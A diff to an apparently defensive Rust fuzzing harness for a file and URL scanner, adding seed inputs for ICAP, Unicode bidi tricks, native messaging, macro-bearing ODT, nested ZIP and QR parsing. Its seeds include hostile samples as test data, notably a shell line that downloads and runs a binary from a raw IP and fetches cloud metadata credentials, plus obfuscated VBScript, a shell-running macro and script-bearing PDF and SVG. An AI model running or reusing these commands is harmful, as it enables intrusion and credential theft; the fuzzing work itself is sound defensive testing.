@@ -73,6 +73,8 @@ const MAGICS: &[&[u8]] = &[
     b"#@~^AAAAAA==\x23",
     b"SCURL\x01\x00\x00",
     b"SCSIM\x01\x00\x00",
+    b"SCNN\x01\x00\x00",
+    b"RESPMOD icap://127.0.0.1/respmod ICAP/1.0\r\nEncapsulated: res-hdr=0, res-body=19\r\n\r\nHTTP/1.1 200 OK\r\n\r\n5\r\nhello\r\n0\r\n\r\n",
 ];
 
 const INTERESTING_U8: &[u8] = &[0x00, 0x01, 0x07, 0x08, 0x09, 0x0A, 0x0D, 0x1F, 0x20, 0x22, 0x28, 0x29, 0x3B, 0x5C, 0x7F, 0x80, 0x90, 0xFE, 0xFF];
@@ -102,8 +104,78 @@ fn builtin_seeds() -> Vec<Vec<u8>> {
     seeds.push(b"Dim x : x = Chr(80+7)&Chr(83)&Chr(99)&Chr(114)&Chr(105)&Chr(112)&Chr(116) : ExecuteGlobal StrReverse(x)".to_vec());
     seeds.push(b"#!/bin/sh\ncd /tmp; wget http://45.33.12.9/m -O a && chmod +x a && ./a; curl http://169.254.169.254/latest/meta-data/iam/security-credentials/".to_vec());
     seeds.push(b"\"2026-01-01\",\"aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\",\"d41d8cd98f00b204e9800998ecf8427e\",\"da39a3ee5e6b4b0d3255bfef95601890afd80709\",\"r\",\"a.exe\",\"exe\",\"app\",\"TestSig\",\"n/a\",\"0\",\"0123456789abcdef0123456789abcdef\",\"3:abc:def\",\"T10D446C82BB86ADE7C604063689BF43193338F6D11B869B131D79B2351E176F0BD8B617\"\n".to_vec());
+    // v0.9.0 surfaces: ICAP/1.0, BiDi + Unicode Tags, Native Messaging, ODT, recursive ZIP, QR luma/PNG
+    seeds.push(b"RESPMOD icap://127.0.0.1/respmod ICAP/1.0\r\nHost: 127.0.0.1\r\nAllow: 204\r\nPreview: 16\r\nEncapsulated: res-hdr=0, res-body=19\r\n\r\nHTTP/1.1 200 OK\r\n\r\n5\r\nhello\r\n0; ieof\r\n\r\n".to_vec());
+    seeds.push(b"OPTIONS icap://127.0.0.1/reqmod ICAP/1.0\r\nHost: 127.0.0.1\r\n\r\n".to_vec());
+    seeds.push("fn check() { /*\u{202E} } \u{2066}if admin\u{2069}*/ }\u{E0049}\u{E0047}\u{E004E}\u{E004F}\u{E0052}\u{E0045}".as_bytes().to_vec());
+    {
+        let payload = br#"{"action":"url_check","url":"https://evil.example/login"}"#;
+        let mut nm = (payload.len() as u32).to_ne_bytes().to_vec();
+        nm.extend_from_slice(payload);
+        seeds.push(nm);
+    }
+    seeds.extend(v090_archive_and_qr_seeds());
     seeds.extend(dmg_seeds());
     seeds
+}
+
+/// Real ODT, recursive nested ZIP, and finder-patterned QR luma + PNG seeds so mutations
+/// immediately penetrate deep inside QR (Reed-Solomon/BCH/affine), ODF CDR, and recursive ZIP CDR.
+fn v090_archive_and_qr_seeds() -> Vec<Vec<u8>> {
+    use std::io::{Cursor, Write};
+    let mut out = Vec::new();
+    // 1. ODT with StarBasic macro
+    let mut odt = Cursor::new(Vec::new());
+    if let Ok(()) = (|| -> std::io::Result<()> {
+        let mut z = zip::ZipWriter::new(&mut odt);
+        let o = zip::write::SimpleFileOptions::default();
+        z.start_file("mimetype", o)?;
+        z.write_all(b"application/vnd.oasis.opendocument.text")?;
+        z.start_file("Basic/Standard/Module1.xml", o)?;
+        z.write_all(b"Sub Main\nShell(\"id\")\nEnd Sub")?;
+        z.start_file("content.xml", o)?;
+        z.write_all(b"<office:doc><script:event-listener/><draw:a xlink:href=\"http://evil.invalid\"/></office:doc>")?;
+        z.finish()?;
+        Ok(())
+    })() {
+        out.push(odt.into_inner());
+    }
+    // 2. Stored + Deflated recursive ZIP containing PDF + SVG
+    let mut inner = Cursor::new(Vec::new());
+    let mut outer = Cursor::new(Vec::new());
+    if let Ok(()) = (|| -> std::io::Result<()> {
+        let mut iz = zip::ZipWriter::new(&mut inner);
+        let st = zip::write::SimpleFileOptions::default().compression_method(zip::CompressionMethod::Stored);
+        iz.start_file("a.pdf", st)?;
+        iz.write_all(b"%PDF-1.7\n1 0 obj<</OpenAction<</S/JavaScript/JS(1)>>>>endobj\n%%EOF")?;
+        iz.start_file("b.svg", st)?;
+        iz.write_all(b"<svg><script>alert(1)</script></svg>")?;
+        iz.finish()?;
+        let mut oz = zip::ZipWriter::new(&mut outer);
+        oz.start_file("inner.zip", st)?;
+        oz.write_all(&inner.into_inner())?;
+        oz.finish()?;
+        Ok(())
+    })() {
+        out.push(outer.into_inner());
+    }
+    // 3. Raw QR-like luma buffer (29x29 with 3 finder patterns) prefixed by (w-21, h-21)
+    let dim = 29usize;
+    let mut luma = vec![255u8; 2 + dim * dim];
+    luma[0] = (dim - 21) as u8;
+    luma[1] = (dim - 21) as u8;
+    for &(r0, c0) in &[(0usize, 0usize), (0, dim - 7), (dim - 7, 0)] {
+        for dr in 0..7 {
+            for dc in 0..7 {
+                let dark = dr == 0 || dr == 6 || dc == 0 || dc == 6 || ((2..=4).contains(&dr) && (2..=4).contains(&dc));
+                if dark {
+                    luma[2 + (r0 + dr) * dim + (c0 + dc)] = 0;
+                }
+            }
+        }
+    }
+    out.push(luma);
+    out
 }
 
 /// A small HFS+ volume (one file, one resource fork, a `decmpfs` attribute) on its own and in a
@@ -481,6 +553,7 @@ fn main() {
                     let t0 = Instant::now();
                     let res = std::panic::catch_unwind(std::panic::AssertUnwindSafe(|| {
                         fuzzing::fuzz_all_parsers(&buf);
+                        fuzzing::fuzz_v090_surfaces(&buf);
                         fuzzing::fuzz_scanner(&db, &buf);
                         fuzzing::fuzz_scanner_urls(&db, &url_db, &buf);
                         fuzzing::fuzz_scanner_sim(&db, &sim_db, &buf);
